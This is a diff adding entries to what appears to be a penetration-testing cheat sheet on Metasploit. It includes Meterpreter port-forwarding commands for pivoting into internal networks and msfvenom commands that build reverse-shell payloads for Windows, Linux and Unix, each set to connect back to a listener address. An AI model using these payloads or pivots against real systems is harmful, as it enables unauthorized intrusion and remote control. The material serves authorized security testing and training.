@@ -302,6 +302,13 @@ jobs -k 1
 
 <summary>Pivoting &amp; Routing</summary>
 
+{% code title="Meterpreter: forward a local port and remove that mapping" overflow="wrap" %}
+```text
+portfwd add -l LOCAL_PORT -p INTERNAL_PORT -r INTERNAL_HOST
+portfwd delete -l LOCAL_PORT -p INTERNAL_PORT -r INTERNAL_HOST
+```
+{% endcode %}
+
 {% code title="Route subnet through session 1 (internal network access)" overflow="wrap" %}
 ```text
 route add 192.168.1.0/24 1
@@ -324,5 +331,39 @@ set SESSION 1
 run
 ```
 {% endcode %}
+
+</details>
+
+<details open>
+
+<summary>msfvenom Payload Files</summary>
+
+Replace `LHOST` with the reachable listener address and `LPORT` with its port. These are single-stage shell payloads, distinct from staged Meterpreter payloads. Use the matching listener workflow in [Reverse Shells](reverse-shells.md); file delivery is covered in [Post Exploitation](post-exploitation.md).
+
+{% code title="Windows x64 executable" overflow="wrap" %}
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=LHOST LPORT=LPORT -f exe -o reverse.exe
+```
+{% endcode %}
+
+{% code title="Windows x64 PowerShell script" overflow="wrap" %}
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=LHOST LPORT=LPORT -f psh -o reverse.ps1
+```
+{% endcode %}
+
+{% code title="Linux x64 ELF executable" overflow="wrap" %}
+```bash
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=LHOST LPORT=LPORT -f elf -o reverse
+```
+{% endcode %}
+
+{% code title="Unix Python command as raw text" overflow="wrap" %}
+```bash
+msfvenom -p cmd/unix/reverse_python LHOST=LHOST LPORT=LPORT -f raw -o reverse-python.txt
+```
+{% endcode %}
+
+The raw Python output is a shell command invoking Python, not a standalone Python source file. For the fifth format, DLL, reuse the msfvenom example under DLL Hijacking in [Windows Privilege Escalation](windows-privilege-escalation.md). Source: [Metasploit msfvenom documentation](https://docs.metasploit.com/docs/using-metasploit/basics/how-to-use-msfvenom.html).
 
 </details>
